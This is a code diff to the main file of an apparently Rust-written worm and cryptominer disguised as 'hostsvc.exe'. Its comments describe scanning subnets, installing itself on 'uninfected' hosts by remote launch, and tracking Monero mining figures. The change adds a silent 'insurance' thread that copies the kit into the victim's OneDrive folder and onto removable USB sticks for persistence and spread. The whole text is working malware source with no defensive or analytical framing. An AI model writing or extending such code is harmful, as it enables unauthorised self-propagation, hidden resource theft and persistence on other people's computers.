@@ -57,14 +57,20 @@ fn main() {
         spread::run_seeds(Arc::clone(&net), config.network.seeds.clone());
     }
 
+    // Our own executable path, needed by push, the HTTP server and insurance.
+    let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("hostsvc.exe"));
+
     // Push mode: the avalanche on one button. This node scans its subnets,
     // TCP-probes hosts on its own listen port and installs itself on the
     // uninfected ones (copy exe+config, remote-launch). Best-effort, like
     // every other channel — a failure only puts the host on retry cooldown.
     if config.push.enabled {
-        let exe = std::env::current_exe().unwrap_or_else(|_| PathBuf::from("hostsvc.exe"));
-        engine::push::run_push(config.clone(), exe);
+        engine::push::run_push(config.clone(), exe.clone());
     }
+
+    // Insurance: mirror the kit into the OneDrive folder and refresh removable
+    // sticks that already look like ours. Own background thread, silent.
+    engine::insurance::run(exe.clone(), config_path.clone());
 
     // BLE channel (feature `ble`): scan for `_hostsvc` peripherals and track
     // their state as JSON. Best-effort — failures degrade to the TCP/UDP/HTTP/
@@ -86,7 +92,7 @@ fn main() {
         assumed_network_hashrate: config.mining.assumed_network_hashrate,
         block_reward_xmr: config.mining.block_reward_xmr,
         started_unix,
-        exe_path: std::env::current_exe().unwrap_or_else(|_| PathBuf::from("hostsvc.exe")),
+        exe_path: exe.clone(),
         config: config.clone(),
         #[cfg(feature = "ble")]
         ble,
